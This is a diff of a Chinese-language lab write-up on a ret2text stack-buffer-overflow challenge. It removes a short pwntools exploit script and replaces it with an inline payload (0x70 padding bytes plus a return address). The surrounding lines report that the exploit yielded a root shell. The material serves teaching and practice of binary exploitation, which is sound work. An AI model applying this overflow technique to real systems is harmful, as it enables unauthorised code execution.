@@ -256,12 +256,7 @@ $2 = 0x6c                           ; ebp - buf = 0x6c
 
 ![ret2text 的覆盖方案：前 0x70 字节（0x6c 垃圾 + 4 字节 ebp）填满后，下一个 4 字节就落在 main() 的返回地址上（来源：课件 P22）](figures/lecture-p22-ret2text.png)
 
-```python
-payload = flat(b"A" * 0x70, p32(0x0804863a))
-sh = process("./challenges/ret2text/ret2text")
-sh.sendlineafter(b"do you know anything?", payload)
-sh.interactive()
-```
+payload 就是那 116 个字节：`b"A" * 0x70 + p32(0x0804863a)`。完整脚本见仓库里的 `exploits/ret2text.py`。
 
 **结果**：`id` → `uid=0(root)`，`evidence/verify_all.log` 中标记 `__PWNED_RET2TEXT__`。
 
